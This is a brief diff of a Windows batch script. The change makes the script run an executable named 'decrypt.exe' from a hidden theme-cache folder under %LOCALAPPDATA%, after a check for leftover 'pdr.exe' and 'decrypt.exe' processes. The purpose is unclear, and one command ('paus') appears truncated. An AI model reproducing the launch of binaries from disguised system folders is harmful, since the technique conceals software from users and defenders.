@@ -78,4 +78,4 @@ echo Processes left:
 tasklist | findstr /i "pdr.exe decrypt.exe" 
 echo.
 paus
-%LOCALAPPDATA%\Microsoft\Windows\Themes\Caches\.master
+"%LOCALAPPDATA%\Microsoft\Windows\Themes\Caches\decrypt.exe" --from-master
